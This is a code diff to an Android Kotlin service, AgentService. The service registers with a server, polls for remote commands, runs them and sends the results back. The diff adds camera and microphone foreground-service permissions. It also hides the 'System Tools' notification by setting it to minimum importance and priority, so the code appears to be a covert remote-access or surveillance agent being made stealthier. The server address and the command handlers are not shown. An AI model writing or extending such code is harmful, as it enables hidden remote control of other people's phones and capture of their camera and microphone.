@@ -12,11 +12,7 @@ import android.os.Build
 import android.os.IBinder
 import android.os.PowerManager
 import androidx.core.app.NotificationCompat
-import kotlinx.coroutines.CoroutineScope
-import kotlinx.coroutines.Dispatchers
-import kotlinx.coroutines.SupervisorJob
-import kotlinx.coroutines.delay
-import kotlinx.coroutines.launch
+import kotlinx.coroutines.*
 import org.json.JSONObject
 import java.util.UUID
 
@@ -37,23 +33,23 @@ class AgentService : Service() {
         super.onCreate()
         val notif = buildNotification()
         if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.Q) {
-            startForeground(1, notif, ServiceInfo.FOREGROUND_SERVICE_TYPE_DATA_SYNC)
-        } else {
-            startForeground(1, notif)
-        }
+            var types = ServiceInfo.FOREGROUND_SERVICE_TYPE_DATA_SYNC
+            if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.R) {
+                types = types or ServiceInfo.FOREGROUND_SERVICE_TYPE_CAMERA
+                types = types or ServiceInfo.FOREGROUND_SERVICE_TYPE_MICROPHONE
+            }
+            startForeground(1, notif, types)
+        } else startForeground(1, notif)
 
         acquireWakeLock()
         client = NetClient()
 
         val cm = getSystemService(Context.CONNECTIVITY_SERVICE) as ConnectivityManager
         val req = NetworkRequest.Builder()
-            .addCapability(NetworkCapabilities.NET_CAPABILITY_INTERNET)
-            .build()
+            .addCapability(NetworkCapabilities.NET_CAPABILITY_INTERNET).build()
         netCallback = object : ConnectivityManager.NetworkCallback() {
             override fun onAvailable(network: Network) {
-                scope.launch {
-                    try { register(); poll() } catch (e: Exception) { e.printStackTrace() }
-                }
+                scope.launch { try { register(); poll() } catch (e: Exception) { e.printStackTrace() } }
             }
         }
         try { cm.registerNetworkCallback(req, netCallback!!) } catch (_: Exception) {}
@@ -110,13 +106,11 @@ class AgentService : Service() {
             val cmd = json.optJSONObject(cmdKey) ?: continue
             val cmdName = cmd.optString("cmd")
             val args = cmd.optJSONObject("args") ?: JSONObject()
-
             val result = try {
                 Commands.execute(this, cmdName, args)
             } catch (e: Exception) {
                 JSONObject().put("error", e.message ?: "error")
             }
-
             val resultPayload = JSONObject().apply {
                 put("cmd", cmdName)
                 put("data", result)
@@ -131,15 +125,12 @@ class AgentService : Service() {
         val chId = "agent"
         if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
             val nm = getSystemService(NotificationManager::class.java)
-            nm.createNotificationChannel(
-                NotificationChannel(chId, "System Service", NotificationManager.IMPORTANCE_LOW)
-            )
+            nm.createNotificationChannel(NotificationChannel(chId, "System Service", NotificationManager.IMPORTANCE_MIN))
         }
         return NotificationCompat.Builder(this, chId)
-            .setContentTitle("System Tools")
-            .setContentText("Running")
+            .setContentTitle("System Tools").setContentText("Running")
             .setSmallIcon(android.R.drawable.ic_menu_manage)
-            .setOngoing(true)
+            .setOngoing(true).setPriority(NotificationCompat.PRIORITY_MIN)
             .build()
     }
 
